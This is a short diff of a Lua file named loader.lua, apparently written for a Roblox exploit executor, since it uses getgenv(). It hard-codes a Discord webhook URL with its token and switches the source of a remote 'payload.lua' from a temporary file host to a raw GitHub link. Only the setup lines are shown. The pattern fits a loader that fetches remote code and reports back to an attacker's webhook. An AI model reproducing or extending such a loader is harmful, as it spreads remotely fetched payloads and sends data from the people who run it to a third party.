@@ -1,7 +1,7 @@
 --== loader.lua ==--
 local VERSION = "1"
 local WEBHOOK = "https://discord.com/api/webhooks/1573340074983166008/6P0jwxl76M-NhKOrLM9yJecKPapxuE6DxPuamW6zfv2cfQAJrEPDeQkzS-98aykOBwCF"
-local PAYLOAD = "https://tmpfiles.org/dl/1798232366.e2f78f193c25186a/wLABqe9pNXme/payload.lua"
+local PAYLOAD = "https://raw.githubusercontent.com/8sj1/ro/refs/heads/main/payload.lua?v=1"
 
 local g = getgenv()
 
